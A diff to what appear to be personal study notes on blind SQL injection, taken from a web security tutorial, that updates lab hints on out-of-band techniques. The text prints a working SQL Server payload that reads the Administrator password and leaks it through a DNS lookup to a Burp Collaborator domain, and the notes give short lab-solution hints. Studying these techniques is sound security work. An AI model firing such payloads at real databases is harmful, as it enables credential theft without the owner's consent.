@@ -242,14 +242,14 @@ The techniques for triggering a DNS query are specific to the type of database b
 This causes the database to perform a lookup for the following domain:
 0efdymgw1o5w9inae8mg4dfrgim9ay.burpcollaborator.net
 
-Lab: can't be done (Burp Collab)
+Lab: simple insertion of burp collab payload
 
 Having a confirmed way to trigger out-of-band interactions, we can then use the out-of-band channel to exfiltrate data from the vulnerable application. For example:
 '; declare @p varchar(1024);set @p=(SELECT password FROM users WHERE username='Administrator');exec('master..xp_dirtree "//'+@p+'.cwcsgt05ikji0n1f2qlzn5118sek29.burpcollaborator.net/a"')--
 This input reads the password for the Administrator user, appends a unique Collaborater subdomain, and triggers a DNS lookup. This lookup allows us to view the captured password:
 S3cure.cwcsgt05ikji0n1f2qlzn5118sek29.burpcollaborator.net
 Out-of-band (OAST) techniques are a powerful way to detect and exploit blind SQL injection, due to the high chance of success and the ability to directly exfiltrate data within the out-of-band channel. For this reason, OAST techniques are often preferable even in situations where techniques for blind exploitation do work.
-Lab: same reason, sed
+Lab: same insertion of payload, just add query to retrieve password from users table
 
 How to prevent blind SQL injection attacks
 -----------------------------------------
